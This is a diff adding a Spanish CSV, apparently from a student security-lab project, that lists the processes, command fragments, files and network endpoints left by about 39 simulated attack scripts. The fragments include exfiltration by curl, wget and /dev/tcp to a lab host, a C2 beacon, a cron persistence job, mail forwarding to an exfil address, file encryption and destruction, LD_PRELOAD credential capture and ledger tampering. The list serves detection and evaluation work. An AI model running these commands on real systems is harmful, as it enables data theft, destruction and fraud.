@@ -1,0 +1,600 @@
+guion,tipo,patron,en_carpeta_lab,motivo
+ATA001_ataque.sh,proceso,openssl,no,openssl enc cifra el CSV con AES-256-CBC
+ATA001_ataque.sh,linea_de_comandos,enc -aes-256-cbc -pbkdf2,no,orden openssl enc -aes-256-cbc -pbkdf2 -salt -in ... -out ...
+ATA001_ataque.sh,linea_de_comandos,-pass pass:tfg-lab-ata001,no,la clave se pasa por argumento en la orden openssl
+ATA001_ataque.sh,fichero,/home/angel/lab-attack/ATA001/datos_clientes_2026.csv.enc,si,"openssl -out ""$ENC"" crea el fichero cifrado"
+ATA001_ataque.sh,fichero,/home/angel/lab-attack/ATA001/datos_clientes_2026.csv,si,el guion crea el CSV en claro que luego cifra
+ATA001_ataque.sh,fichero,/home/angel/lab-attack/ATA001/datos_clientes_2026.recovered.csv,si,openssl enc -d escribe la copia descifrada
+ATA002_ataque.sh,proceso,dd,no,dd sobrescribe el objetivo con ceros
+ATA002_ataque.sh,linea_de_comandos,if=/dev/zero,no,"dd if=""$SOURCE"" (/dev/zero) of=objetivo"
+ATA002_ataque.sh,linea_de_comandos,iflag=count_bytes,no,segundo dd sobrescribe todo el tamano del fichero con count_bytes
+ATA002_ataque.sh,fichero,/home/angel/lab-legit/ATA002_scratch_dd.txt,si,"fichero destruido/sobrescrito por dd of=""$TARGET"""
+ATA003_ataque.sh,proceso,rm,no,rm -rf borra el directorio de copias de seguridad
+ATA003_ataque.sh,linea_de_comandos,-rf /home/angel/lab-legit/copias_seguridad,no,"rm -rf ""$RP"""
+ATA003_ataque.sh,fichero,/home/angel/lab-legit/copias_seguridad/*,si,"el directorio de copias y sus ficheros (backup_full, dump_postgres) son borrados"
+ATA004_ataque.sh,proceso,systemctl,no,"systemctl stop ""$SERVICE"" detiene un servicio"
+ATA004_ataque.sh,linea_de_comandos,stop cron,no,orden systemctl stop con SERVICE=cron por defecto
+ATA004_ataque.sh,servicio_o_tarea,cron,no,el servicio cron es detenido por systemctl stop
+ATA005_ataque.sh,proceso,dd,no,dd sobrescribe el fichero de backup con datos aleatorios
+ATA005_ataque.sh,proceso,shred,no,shred sobrescribe y elimina el fichero de notas
+ATA005_ataque.sh,linea_de_comandos,if=/dev/urandom,no,dd if=/dev/urandom of=backup conv=notrunc
+ATA005_ataque.sh,linea_de_comandos,shred -n 1 -z -u,no,"orden shred con sobrescritura, puesta a cero y borrado"
+ATA005_ataque.sh,fichero,/home/angel/lab-attack/ATA005/backup_completo_2026-09.bin,si,fichero sobrescrito por dd con datos aleatorios
+ATA005_ataque.sh,fichero,/home/angel/lab-attack/ATA005/notas_operaciones.txt,si,fichero creado y destruido con shred -u
+ATA006_ataque.sh,proceso,sed,no,sed -i modifica el CSV de clientes en sitio
+ATA006_ataque.sh,linea_de_comandos,"Comercial Delta SA,A87654321,999999,",no,sed -i altera la facturacion del cliente 1002
+ATA006_ataque.sh,linea_de_comandos,Mallory Consulting SL,no,sed -i anade una fila falsa 1004 al final del fichero
+ATA006_ataque.sh,fichero,/home/angel/lab-legit/datos_clientes_2026.csv,si,el CSV es modificado dos veces con sed -i
+ATA007_ataque.sh,proceso,cp,no,cp copia la pagina de defacement sobre el index publico
+ATA007_ataque.sh,linea_de_comandos,defacement.html,no,"cp ""$SRC"" ""$DST"" con SRC=defacement.html"
+ATA007_ataque.sh,fichero,/home/angel/lab-legit/public_site/index.html,si,fichero publico sobrescrito por cp
+ATA007_ataque.sh,fichero,/home/angel/lab-attack/ATA007/defacement.html,si,fichero origen leido por cp
+ATA008_ataque.sh,proceso,wget,no,wget envia un fichero por HTTP POST
+ATA008_ataque.sh,linea_de_comandos,--post-file=/home/angel/lab-attack/ATA008/src/artifact,no,"wget --post-file=""$INPUT"" exfiltra el fichero"
+ATA008_ataque.sh,red,192.168.65.1:9090 tcp,no,wget conecta con ENDPOINT http://192.168.65.1:9090/
+ATA008_ataque.sh,fichero,/home/angel/lab-attack/ATA008/src/artifact,si,fichero leido y enviado por wget --post-file
+ATA009_ataque.sh,proceso,curl,no,curl hace POST del CSV a un endpoint externo
+ATA009_ataque.sh,linea_de_comandos,--data-binary @/home/angel/lab-attack/ATA009/informe_ventas_2026-Q3.csv,no,"curl --data-binary ""@${EXFIL}"" sube el fichero"
+ATA009_ataque.sh,linea_de_comandos,192.168.65.1:9090/api/upload/informe_ventas_2026-Q3.csv,no,URL destino de la exfiltracion en la orden curl
+ATA009_ataque.sh,red,192.168.65.1:9090 tcp,no,curl POST a http://192.168.65.1:9090
+ATA009_ataque.sh,fichero,/home/angel/lab-attack/ATA009/informe_ventas_2026-Q3.csv,si,fichero exfiltrado leido por curl (--data-binary)
+ATA010_ataque.sh,proceso,curl,no,curl envia la baliza C2 por POST
+ATA010_ataque.sh,linea_de_comandos,User-Agent: TFG-C2-Beacon/1.0,no,curl --header 'User-Agent: TFG-C2-Beacon/1.0'
+ATA010_ataque.sh,linea_de_comandos,192.168.65.1:9090/c2/beacon,no,URL del canal C2 en la orden curl
+ATA010_ataque.sh,red,192.168.65.1:9090 tcp,no,curl POST a http://192.168.65.1:9090/c2/beacon
+ATA010_ataque.sh,fichero,/home/angel/lab-attack/ATA010/beacon_c2.txt,si,fichero leido por curl --data-binary @beacon
+ATA011_ataque.sh,proceso,cp,no,cp -f copia los tres CSV al directorio de staging
+ATA011_ataque.sh,linea_de_comandos,cp -f /home/angel/lab-attack/ATA011/recoleccion/,no,"cp -f ""$SRC/..."" ""$STAGE/"""
+ATA011_ataque.sh,fichero,/home/angel/lab-attack/ATA011/staging/*,si,"mkdir -p ""$STAGE"" y cp crean ficheros reunidos en staging"
+ATA011_ataque.sh,fichero,/home/angel/lab-attack/ATA011/staging_manifest.sha256,si,"sha256sum ./* > ""$MANIFEST"" crea el manifiesto"
+ATA011_ataque.sh,fichero,/home/angel/lab-attack/ATA011/recoleccion/*,si,los CSV de origen son leidos por cp
+ATA012_ataque.sh,proceso,find,no,find /etc localiza ficheros de configuracion para recolectar
+ATA012_ataque.sh,proceso,cp,no,"find -exec cp -t ""$OUT"" copia los ficheros encontrados"
+ATA012_ataque.sh,proceso,tar,no,tar czf empaqueta lo recolectado
+ATA012_ataque.sh,linea_de_comandos,find /etc -maxdepth 2 -type f -readable,no,orden find de recoleccion automatica
+ATA012_ataque.sh,linea_de_comandos,czf /home/angel/lab-attack/ATA012/collected.tar.gz,no,"tar czf ""$TAR"" -C ""$OUT"" ."
+ATA012_ataque.sh,fichero,/home/angel/lab-attack/ATA012/collected/*,si,"cp -t ""$OUT"" copia aqui los ficheros de /etc"
+ATA012_ataque.sh,fichero,/home/angel/lab-attack/ATA012/collected.tar.gz,si,tar crea el archivo comprimido
+ATA013_ataque.sh,proceso,python3,no,python3 -c comprime /etc/passwd con gzip
+ATA013_ataque.sh,linea_de_comandos,import gzip; input_file,no,argumento -c de python3 con el codigo de compresion
+ATA013_ataque.sh,fichero,/home/angel/lab-attack/ATA013/passwd.gz,si,"gzip.GzipFile(...,'wb') crea el archivo comprimido"
+ATA013_ataque.sh,fichero,/etc/passwd,no,python3 lee /etc/passwd para archivarlo
+ATA014_ataque.sh,proceso,grep,no,grep -a '^Subject:' extrae los asuntos del buzon
+ATA014_ataque.sh,proceso,cp,no,cp -f copia el mbox al directorio de recoleccion
+ATA014_ataque.sh,linea_de_comandos,Subject:,no,"grep -a '^Subject:' ""$BOX"" > asuntos.txt"
+ATA014_ataque.sh,fichero,/home/angel/lab-legit/mailbox_angel_2026.mbox,si,buzon de correo creado y leido por grep/cp
+ATA014_ataque.sh,fichero,/home/angel/lab-attack/ATA014/collected/asuntos.txt,si,grep redirige los asuntos aqui
+ATA014_ataque.sh,fichero,/home/angel/lab-attack/ATA014/collected/mailbox_angel_2026.mbox,si,cp -f copia el buzon aqui
+ATA014_ataque_rev.sh,proceso,grep,no,grep -a '^Subject:' extrae los asuntos del buzon
+ATA014_ataque_rev.sh,proceso,cp,no,cp -f copia el mbox al directorio de recoleccion
+ATA014_ataque_rev.sh,linea_de_comandos,Subject:,no,"grep -a '^Subject:' ""$BOX"" > asuntos.txt"
+ATA014_ataque_rev.sh,fichero,/home/angel/lab-legit/mailbox_angel_2026.mbox,si,buzon de correo leido por grep y cp
+ATA014_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA014/collected/asuntos.txt,si,grep redirige los asuntos aqui
+ATA014_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA014/collected/mailbox_angel_2026.mbox,si,cp -f copia el buzon aqui
+ATA015_ataque.sh,proceso,cp,no,cp -f copia las reglas de reenvio a collected
+ATA015_ataque.sh,proceso,grep,no,grep -n localiza la direccion de destino en .forward y .procmailrc
+ATA015_ataque.sh,linea_de_comandos,dropbox@exfil-lab.example,no,"grep -n ""$EXFIL"" ""$FWD"" ""$PROC"""
+ATA015_ataque.sh,fichero,/home/angel/lab-legit/.forward,si,"cat > ""$FWD"" crea la regla de reenvio de correo"
+ATA015_ataque.sh,fichero,/home/angel/lab-legit/.procmailrc,si,"cat > ""$PROC"" crea la regla procmail con ! dropbox@exfil-lab.example"
+ATA015_ataque.sh,fichero,/home/angel/lab-attack/ATA015/collected/*,si,cp -f copia forward y procmailrc a collected
+ATA016_ataque.sh,proceso,grep,no,grep -a -oE extrae los codigos de cliente del fichero SQLite
+ATA016_ataque.sh,proceso,cp,no,cp -f copia la base de datos completa
+ATA016_ataque.sh,linea_de_comandos,grep -a -oE,no,grep -a -oE sobre el .db para extraer codigos cli####
+ATA016_ataque.sh,fichero,/home/angel/lab-legit/clientes_clientes.db,si,el guion crea la BD SQLite con sqlite3 y despues la lee con grep y cp
+ATA016_ataque.sh,fichero,/home/angel/lab-attack/ATA016/collected/clientes.db,si,cp -f copia la BD a collected
+ATA016_ataque.sh,fichero,/home/angel/lab-attack/ATA016/collected/clientes_codigos.txt,si,grep redirige los codigos extraidos
+ATA016_ataque_rev.sh,proceso,grep,no,grep -a -oE extrae los codigos de cliente del fichero SQLite
+ATA016_ataque_rev.sh,proceso,cp,no,cp -f copia la base de datos completa
+ATA016_ataque_rev.sh,linea_de_comandos,grep -a -oE,no,grep -a -oE sobre el .db para extraer codigos cli####
+ATA016_ataque_rev.sh,fichero,/home/angel/lab-legit/clientes_clientes.db,si,BD SQLite leida por grep y cp
+ATA016_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA016/collected/clientes.db,si,cp -f copia la BD a collected
+ATA016_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA016/collected/clientes_codigos.txt,si,grep redirige los codigos extraidos
+ATA017_ataque.sh,proceso,sed,no,sed -i altera el libro de cuentas anadiendo una transferencia fraudulenta
+ATA017_ataque.sh,proceso,cp,no,cp -f copia libro y cartera a collected
+ATA017_ataque.sh,linea_de_comandos,TRF-9999 Transferencia Mallory Consulting SL,no,"sed -i '$a 2026-09-29,TRF-9999 ...' inyecta la transferencia"
+ATA017_ataque.sh,fichero,/home/angel/lab-legit/libro_cuentas_2026.csv,si,libro creado y modificado dos veces con sed -i
+ATA017_ataque.sh,fichero,/home/angel/lab-legit/cartera_simulada.txt,si,cartera creada y luego copiada por cp
+ATA017_ataque.sh,fichero,/home/angel/lab-attack/ATA017/collected/libro_cuentas_2026.csv,si,cp -f copia el libro manipulado
+ATA017_ataque.sh,fichero,/home/angel/lab-attack/ATA017/collected/cartera_simulada.txt,si,cp -f copia la cartera sustraida
+ATA018_ataque.sh,proceso,tee,no,tee captura la sesion de terminal a un fichero (keylogger)
+ATA018_ataque.sh,proceso,logger,no,logger registra la credencial capturada en syslog
+ATA018_ataque.sh,linea_de_comandos,tee /home/angel/lab-attack/ATA018/keylog_capture.log,no,"tee ""$LOG"" duplica la entrada hacia el fichero de captura"
+ATA018_ataque.sh,linea_de_comandos,logger -t tfg-lab-keylog,no,logger -t tfg-lab-keylog escribe la clave capturada en el registro del sistema
+ATA018_ataque.sh,fichero,/home/angel/lab-attack/ATA018/keylog_capture.log,si,fichero creado por tee con la sesion y la credencial
+ATA019_ataque.sh,proceso,openssl,no,openssl enc cifra el extracto antes de enviarlo
+ATA019_ataque.sh,linea_de_comandos,-aes-256-cbc -salt -pbkdf2 -iter 10000,no,orden openssl enc de cifrado simetrico
+ATA019_ataque.sh,linea_de_comandos,pass:TFG-Lab-2026-toy-key,no,clave simetrica pasada a openssl por -pass
+ATA019_ataque.sh,red,192.168.65.1:9091 tcp,no,"exec 3<>/dev/tcp/192.168.65.1/9091 y cat ""$ENC"" >&3 envia el blob cifrado"
+ATA019_ataque.sh,fichero,/home/angel/lab-attack/ATA019/extracto_clientes_2026.txt.enc,si,openssl -out crea el fichero cifrado que se envia
+ATA019_ataque.sh,fichero,/home/angel/lab-attack/ATA019/extracto_clientes_2026.txt,si,fichero en claro creado y leido por openssl
+ATA020_ataque.sh,proceso,curl,no,"bucle de curl POST, uno por CSV del staging"
+ATA020_ataque.sh,linea_de_comandos,--data-binary @/home/angel/lab-attack/ATA020/staging/,no,"curl --data-binary ""@${f}"" por cada fichero"
+ATA020_ataque.sh,linea_de_comandos,192.168.65.1:9090/api/exfil/,no,URL base de la exfiltracion automatica
+ATA020_ataque.sh,red,192.168.65.1:9090 tcp,no,varias conexiones HTTP POST al receptor
+ATA020_ataque.sh,fichero,/home/angel/lab-attack/ATA020/staging/*.csv,si,ficheros CSV creados en staging y leidos por curl
+ATA021_ataque.sh,proceso,crontab,no,crontab - instala la entrada y crontab -r la retira
+ATA021_ataque.sh,proceso,curl,no,cron_job.sh lanza curl POST desde cron
+ATA021_ataque.sh,linea_de_comandos,/bin/bash ./cron_job.sh,no,la entrada de cron ejecuta cron_job.sh cada minuto
+ATA021_ataque.sh,linea_de_comandos,192.168.65.1:9090/api/scheduled/dato_programado.csv,no,URL destino del curl lanzado por cron
+ATA021_ataque.sh,servicio_o_tarea,crontab de usuario angel (cron_job.sh),no,"printf ""$LINES"" | crontab - crea una tarea programada cada minuto"
+ATA021_ataque.sh,fichero,/var/spool/cron/crontabs/angel,no,crontab - escribe aqui y crontab -r lo borra
+ATA021_ataque.sh,red,192.168.65.1:9090 tcp,no,curl lanzado por cron envia el CSV
+ATA022_ataque.sh,proceso,git,no,git init/add/commit/push mueve el fichero a un repositorio
+ATA022_ataque.sh,linea_de_comandos,init --bare /home/angel/lab-attack/ATA022/repo.git,no,"git init --bare ""$BARE"" crea el repositorio destino"
+ATA022_ataque.sh,linea_de_comandos,push -q -u origin,no,git push envia el commit al repositorio
+ATA022_ataque.sh,fichero,/home/angel/lab-attack/ATA022/repo.git/*,si,el repositorio bare recibe objetos y refs del push
+ATA022_ataque.sh,fichero,/home/angel/lab-attack/ATA022/work/codigo_fuente_secreto.ini,si,cp -f copia el fichero al arbol de trabajo git
+ATA022_ataque.sh,fichero,/home/angel/lab-attack/ATA022/codigo_fuente_secreto.ini,si,"fichero exfiltrado, leido por cp y sha256sum"
+ATA023_ataque.sh,proceso,curl,no,curl POST de 32 MiB desde stdin
+ATA023_ataque.sh,linea_de_comandos,--data-binary @-,no,curl lee el cuerpo desde stdin (head -c ... /dev/zero)
+ATA023_ataque.sh,linea_de_comandos,192.168.65.1:9090/api/bw/hog,no,URL destino del flujo de 32 MiB
+ATA023_ataque.sh,red,192.168.65.1:9090 tcp,no,conexion HTTP POST con gran volumen
+ATA024_ataque.sh,proceso,useradd,no,useradd -m crea la cuenta desechable
+ATA024_ataque.sh,proceso,userdel,no,userdel -r elimina la cuenta
+ATA024_ataque.sh,proceso,passwd,no,passwd -l bloquea la cuenta
+ATA024_ataque.sh,linea_de_comandos,useradd -m -s /bin/bash tfg-victim01,no,"sudo_cmd useradd -m -s /bin/bash ""$DUSER"""
+ATA024_ataque.sh,linea_de_comandos,passwd -l tfg-victim01,no,"sudo_cmd passwd -l ""$DUSER"" bloquea el acceso"
+ATA024_ataque.sh,servicio_o_tarea,tfg-victim01,no,"cuenta creada, bloqueada y borrada por el guion"
+ATA024_ataque.sh,fichero,/etc/passwd,no,useradd y userdel modifican /etc/passwd
+ATA024_ataque.sh,fichero,/etc/shadow,no,"useradd, passwd -l y userdel modifican /etc/shadow"
+ATA024_ataque_rev.sh,proceso,passwd,no,passwd cambia la contrasena de la cuenta desechable
+ATA024_ataque_rev.sh,linea_de_comandos,passwd tfg-victim01,no,"sudo -S passwd ""$DUSER"" con la nueva clave por stdin"
+ATA024_ataque_rev.sh,fichero,/etc/shadow,no,passwd modifica el hash en /etc/shadow
+ATA024_ataque_rev.sh,servicio_o_tarea,tfg-victim01,no,cuenta cuya contrasena es cambiada
+ATA025_ataque.sh,proceso,yes,no,yes >/dev/null lanzado en 2 trabajadores satura la CPU (minado/secuestro de computo simulado)
+ATA025_ataque.sh,proceso,timeout,no,timeout acota cada yes a DURATION segundos
+ATA025_ataque.sh,linea_de_comandos,--signal=TERM 10s yes,no,"timeout --signal=TERM ""${DURATION}s"" yes"
+ATA026_ataque.sh,proceso,nc,no,nc hace de proxy escuchando y reenviando hacia el receptor
+ATA026_ataque.sh,proceso,sed,no,sed -u reescribe el flujo en transito
+ATA026_ataque.sh,linea_de_comandos,nc -l 127.0.0.1 8082,no,"timeout 10 nc -l ""$PROXY_BIND"" ""$PROXY_PORT"" escucha como proxy"
+ATA026_ataque.sh,linea_de_comandos,nc -q 1 192.168.65.1 9091,no,nc reenvia el dato manipulado al receptor
+ATA026_ataque.sh,linea_de_comandos,s/importe=100/importe=9999/,no,sed -u 's/importe=100/importe=9999/' modifica el cuerpo
+ATA026_ataque.sh,red,192.168.65.1:9091 tcp,no,"nc -q 1 ""$HOST"" ""$RPORT"" envia el cuerpo manipulado"
+ATA026_ataque.sh,red,127.0.0.1:8082 tcp,no,"el emisor conecta al proxy local con nc -q 1 ""$PROXY_BIND"" ""$PROXY_PORT"""
+ATA026_ataque.sh,fichero,/home/angel/lab-attack/ATA026/original.txt,si,dato original leido por nc y creado por el guion
+ATA027_ataque.sh,proceso,wipefs,no,wipefs -a borra las firmas de la estructura del disco
+ATA027_ataque.sh,proceso,dd,no,dd sobrescribe los primeros 2048 sectores de la imagen
+ATA027_ataque.sh,proceso,losetup,no,losetup --find --show asocia la imagen a un dispositivo loop
+ATA027_ataque.sh,linea_de_comandos,wipefs -a /home/angel/lab-attack/ATA027/disk.img,no,"wipefs -a ""$IMG"""
+ATA027_ataque.sh,linea_de_comandos,bs=512 count=2048 conv=notrunc,no,"dd of=""$IMG"" bs=512 count=2048 conv=notrunc destruye la tabla de particiones"
+ATA027_ataque.sh,linea_de_comandos,losetup --find --show,no,orden losetup para montar la imagen via loop
+ATA027_ataque.sh,fichero,/home/angel/lab-attack/ATA027/disk.img,si,"imagen creada, formateada y luego destruida con wipefs y dd"
+ATA027_ataque.sh,fichero,/home/angel/lab-attack/ATA027/estructura_despues.txt,si,file -s | tee escribe la comprobacion tras el wipe
+ATA028_ataque.sh,proceso,nc,no,nc -l abre el portal falso que escucha en un puerto
+ATA028_ataque.sh,proceso,curl,no,curl envia el POST con credenciales al portal falso
+ATA028_ataque.sh,linea_de_comandos,nc -l 127.0.0.1 8081,no,"timeout 10 nc -l ""$BIND"" ""$PORT"" escucha como portal"
+ATA028_ataque.sh,linea_de_comandos,usuario=demo&clave=demo-solo-juguete,no,curl --data envia credenciales en el cuerpo
+ATA028_ataque.sh,linea_de_comandos,127.0.0.1:8081/portal/login,no,URL del portal falso en la orden curl
+ATA028_ataque.sh,red,127.0.0.1:8081 tcp,no,curl conecta al portal falso en local
+ATA028_ataque.sh,fichero,/home/angel/lab-attack/ATA028/request.http,si,"nc > ""$CAP"" guarda la peticion con las credenciales"
+ATA029_ataque.sh,proceso,cp,no,cp -f copia los ficheros dirigidos al directorio loot
+ATA029_ataque.sh,linea_de_comandos,cp -f /home/angel/lab-legit/srv_data/,no,"cp -f ""${SRCDIR}/${f}"" ""${OUT}/${f}"""
+ATA029_ataque.sh,fichero,/home/angel/lab-legit/srv_data/*,si,"empleados_2026.csv, notas_direccion.txt y config_servicio.conf son creados y leidos por cp"
+ATA029_ataque.sh,fichero,/home/angel/lab-attack/ATA029/loot/*,si,cp deja aqui las copias recolectadas
+ATA029_ataque_rev.sh,proceso,find,no,find . ! -executable -exec recorre ficheros buscando bases SQLite
+ATA029_ataque_rev.sh,proceso,strings,no,head -c 15 {} | strings identifica la cabecera SQLite
+ATA029_ataque_rev.sh,linea_de_comandos,find . ! -executable -exec bash -c,no,orden atomica de descubrimiento y volcado
+ATA029_ataque_rev.sh,linea_de_comandos,SQLite format 3,no,el bash -c compara la cabecera con SQLite format 3
+ATA029_ataque_rev.sh,linea_de_comandos,./sqlite_dump.sh,no,para cada BD detectada ejecuta sqlite_dump.sh que vuelca tablas y filas
+ATA029_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA029/gta.db,si,base SQLite encontrada y volcada por find y sqlite_dump.sh
+ATA030_ataque.sh,proceso,tar,no,tar -czf comprime el staging en un archivo
+ATA030_ataque.sh,linea_de_comandos,tar -czf /home/angel/lab-attack/ATA030/collected_ATA030.tar.gz,no,"tar -czf ""$ARCH"" -C ""$BASE"" staging"
+ATA030_ataque.sh,fichero,/home/angel/lab-attack/ATA030/collected_ATA030.tar.gz,si,tar crea el archivo comprimido
+ATA030_ataque.sh,fichero,/home/angel/lab-attack/ATA030/staging/*,si,los tres ficheros del staging son creados y leidos por tar
+ATA030_ataque_rev.sh,proceso,tar,no,tar -cvzf comprime el staging en un archivo
+ATA030_ataque_rev.sh,linea_de_comandos,tar -cvzf /home/angel/lab-attack/ATA030/collected_ATA030.tar.gz,no,"tar -cvzf ""$ARCH"" ""$STAGE"""
+ATA030_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA030/collected_ATA030.tar.gz,si,tar crea el archivo comprimido
+ATA030_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA030/staging/*,si,ficheros del staging leidos por tar
+ATA031_ataque.sh,proceso,cp,no,cp -f genera 25 copias del mensaje en el Maildir
+ATA031_ataque.sh,linea_de_comandos,cp -f /home/angel/lab-attack/ATA031/msg_template.eml,no,"cp -f ""$TEMPLATE"" ""$dst"" repetido N veces"
+ATA031_ataque.sh,fichero,/home/angel/lab-legit/Maildir/new/bomb_*.eml,si,creacion masiva de 25 mensajes bomb_NNN.eml
+ATA031_ataque.sh,fichero,/home/angel/lab-attack/ATA031/msg_template.eml,si,plantilla creada por cat y leida por cp
+ATA032_ataque.sh,proceso,sed,no,sed -i altera el libro contable en sitio
+ATA032_ataque.sh,linea_de_comandos,"Pago proveedor Delta,1230.00,22220.00",no,sed -i cambia importe y saldo del asiento A-1002
+ATA032_ataque.sh,linea_de_comandos,"Ajuste manual no autorizado,999999.99",no,sed -i '$a A-1004...' anade un asiento falso
+ATA032_ataque.sh,fichero,/home/angel/lab-legit/finanzas/ledger_2026.csv,si,ledger modificado dos veces por sed -i
+ATA033_ataque.sh,proceso,cp,no,cp -f sobrescribe el index del webroot interno con la pagina de defacement
+ATA033_ataque.sh,linea_de_comandos,cp -f /home/angel/lab-attack/ATA033/deface_internal.html,no,"cp -f ""$SRC"" ""$DST"""
+ATA033_ataque.sh,fichero,/home/angel/lab-legit/intranet_web/index.html,si,index del webroot interno sobrescrito
+ATA033_ataque.sh,fichero,/home/angel/lab-attack/ATA033/deface_internal.html,si,pagina de defacement leida por cp
+ATA034_ataque.sh,fichero,/home/angel/lab-attack/ATA034/collected_ATA034.arc,si,"el bucle de builtins escribe el archivo propio con printf >> ""$ARC"""
+ATA034_ataque.sh,fichero,/home/angel/lab-attack/ATA034/staging/*,si,los tres ficheros de staging son creados y leidos por el bucle read
+ATA034_ataque.sh,fichero,/home/angel/lab-attack/ATA034/reconstructed/*,si,la reconstruccion escribe aqui los ficheros originales
+ATA034_ataque.sh,texto_de_guion,PATH=/nonexistent,no,se vacia PATH para archivar solo con builtins (sin binarios externos)
+ATA034_ataque.sh,texto_de_guion,ATA034-CUSTOM-ARCHIVE v1,no,cabecera magica del formato de archivo propio escrita al archivo
+ATA035_ataque.sh,proceso,credfetch,no,credfetch se ejecuta con LD_PRELOAD que intercepta fgets y getenv
+ATA035_ataque.sh,linea_de_comandos,credfetch /home/angel/lab-attack/ATA035/credencial_simulada.txt,no,"SERVICE_TOKEN=... LD_PRELOAD=""$SO"" ""$CF"" ""$CRED"""
+ATA035_ataque.sh,fichero,/home/angel/lab-attack/ATA035/hook.so,si,base64 -d crea la libreria hook y se carga por LD_PRELOAD
+ATA035_ataque.sh,fichero,/home/angel/lab-attack/ATA035/hook_capture.log,si,el hook escribe aqui el token y la contrasena capturados
+ATA035_ataque.sh,fichero,/home/angel/lab-attack/ATA035/credencial_simulada.txt,si,fichero con la contrasena creado y leido por credfetch (fgets)
+ATA035_ataque.sh,texto_de_guion,ejecucion con LD_PRELOAD,no,texto del guion que lanza el programa con LD_PRELOAD para hookear la API
+ATA035_ataque_rev.sh,proceso,credfetch,no,credfetch se ejecuta con LD_PRELOAD que intercepta fgets y getenv
+ATA035_ataque_rev.sh,linea_de_comandos,credfetch /home/angel/lab-attack/ATA035/credencial_simulada.txt,no,"SERVICE_TOKEN=... LD_PRELOAD=""$SO"" ""$CF"" ""$CRED"""
+ATA035_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA035/hook.so,si,libreria hook cargada por LD_PRELOAD
+ATA035_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA035/hook_capture.log,si,el hook escribe aqui el token y la contrasena capturados
+ATA035_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA035/credencial_simulada.txt,si,fichero con la contrasena leido por credfetch (fgets)
+ATA035_ataque_rev.sh,texto_de_guion,ejecucion con LD_PRELOAD,no,texto del guion que lanza el programa con LD_PRELOAD para hookear la API
+ATA036_ataque.sh,proceso,memedit,no,memedit hace ptrace attach y escribe en la memoria de otro proceso
+ATA036_ataque.sh,proceso,target,no,el guion lanza el proceso objetivo cuyo dato sera alterado
+ATA036_ataque.sh,linea_de_comandos,SALDO=1000 SALDO=9999,no,"""$MED"" ""$PID"" ""$OLD"" ""$NEW"" cambia SALDO=1000 por SALDO=9999"
+ATA036_ataque.sh,fichero,/proc/*/maps,no,memedit lee /proc/PID/maps para localizar regiones escribibles
+ATA036_ataque.sh,fichero,/home/angel/lab-attack/ATA036/memedit,si,base64 -d crea el binario que hace ptrace
+ATA036_ataque.sh,fichero,/home/angel/lab-attack/ATA036/target_state.log,si,el proceso objetivo escribe aqui el dato antes y despues de la edicion en memoria
+ATA036_ataque_rev.sh,proceso,memedit,no,memedit hace ptrace attach y escribe en la memoria del proceso objetivo
+ATA036_ataque_rev.sh,linea_de_comandos,SALDO=1000 SALDO=9999,no,"""$MED"" ""$PID"" ""$OLD"" ""$NEW"" cambia SALDO=1000 por SALDO=9999"
+ATA036_ataque_rev.sh,fichero,/proc/*/maps,no,memedit lee /proc/PID/maps para localizar regiones escribibles
+ATA036_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA036/target_state.log,si,el proceso objetivo escribe aqui el dato modificado
+ATA037_ataque.sh,proceso,dd,no,dd sobrescribe el dato con datos aleatorios dentro de la imagen montada
+ATA037_ataque.sh,proceso,losetup,no,losetup --find --show asocia la imagen a un dispositivo loop
+ATA037_ataque.sh,proceso,mount,no,mount del dispositivo loop para escribir en el sistema de ficheros
+ATA037_ataque.sh,proceso,mkfs.ext4,no,mkfs.ext4 -F formatea la imagen
+ATA037_ataque.sh,linea_de_comandos,if=/dev/urandom of=/home/angel/lab-attack/ATA037/mnt/datos_confidenciales.bin,no,dd sobrescribe 4 MiB del dato con aleatorios (conv=notrunc)
+ATA037_ataque.sh,linea_de_comandos,losetup --find --show,no,orden losetup sobre la imagen
+ATA037_ataque.sh,fichero,/home/angel/lab-attack/ATA037/mnt/datos_confidenciales.bin,si,dato creado con ceros y luego sobrescrito con dd
+ATA037_ataque.sh,fichero,/home/angel/lab-attack/ATA037/disk.img,si,"imagen de disco creada, formateada y escrita via loop"
+ATA037_ataque_rev.sh,proceso,dd,no,dd sobrescribe el dato con datos aleatorios dentro de la imagen montada
+ATA037_ataque_rev.sh,proceso,losetup,no,losetup --find --show asocia la imagen a un dispositivo loop
+ATA037_ataque_rev.sh,proceso,mount,no,mount del dispositivo loop para escribir en el sistema de ficheros
+ATA037_ataque_rev.sh,linea_de_comandos,if=/dev/urandom of=/home/angel/lab-attack/ATA037/mnt/datos_confidenciales.bin,no,dd sobrescribe 4 MiB del dato con aleatorios (conv=notrunc)
+ATA037_ataque_rev.sh,linea_de_comandos,losetup --find --show,no,orden losetup sobre la imagen
+ATA037_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA037/mnt/datos_confidenciales.bin,si,dato sobrescrito con aleatorios
+ATA037_ataque_rev.sh,fichero,/home/angel/lab-attack/ATA037/disk.img,si,imagen de disco montada via loop y escrita
+ATA038_ataque.sh,proceso,shutdown,no,shutdown -r +1 programa el reinicio de la maquina
+ATA038_ataque.sh,linea_de_comandos,shutdown -r,no,"sudo_cmd shutdown -r +1 ""mensaje"""
+ATA038_ataque.sh,linea_de_comandos,reinicio programado de la VM victima,no,mensaje de la orden shutdown
+ATA038_ataque.sh,fichero,/run/systemd/shutdown/scheduled,no,shutdown -r +1 crea el fichero de apagado programado de systemd
+ATA038_ataque_rev.sh,proceso,shutdown,no,shutdown -r +1 programa el reinicio de la maquina
+ATA038_ataque_rev.sh,linea_de_comandos,shutdown -r,no,"sudo_cmd shutdown -r +1 ""mensaje"""
+ATA038_ataque_rev.sh,linea_de_comandos,reinicio programado de la VM victima,no,mensaje de la orden shutdown
+ATA038_ataque_rev.sh,fichero,/run/systemd/shutdown/scheduled,no,shutdown -r +1 crea el fichero de apagado programado de systemd
+ATA039_ataque.sh,proceso,rsync,no,rsync recolecta el recurso compartido remoto
